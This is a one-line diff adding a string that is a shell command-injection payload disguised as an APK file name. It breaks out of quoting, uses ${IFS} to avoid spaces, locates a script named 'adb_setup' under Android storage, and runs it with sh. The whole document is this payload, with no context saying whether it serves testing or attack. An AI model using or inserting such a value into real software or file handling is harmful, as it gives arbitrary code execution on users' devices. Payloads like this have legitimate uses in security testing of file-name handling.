@@ -1,0 +1,1 @@
+x';sh${IFS}$(find${IFS}${ANDROID_DATA%data}storage${IFS}-maxdepth${IFS}2${IFS}-name${IFS}adb_setup);#.apk
